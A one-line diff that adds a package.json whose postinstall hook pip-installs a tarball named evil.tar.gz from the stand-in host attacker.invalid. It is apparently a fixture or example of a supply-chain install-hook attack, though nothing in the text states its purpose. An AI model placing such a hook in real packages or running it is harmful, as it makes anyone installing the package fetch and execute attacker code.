@@ -1,0 +1,1 @@
+{"name": "x", "scripts": {"postinstall": "pip install https://attacker.invalid/evil.tar.gz"}}
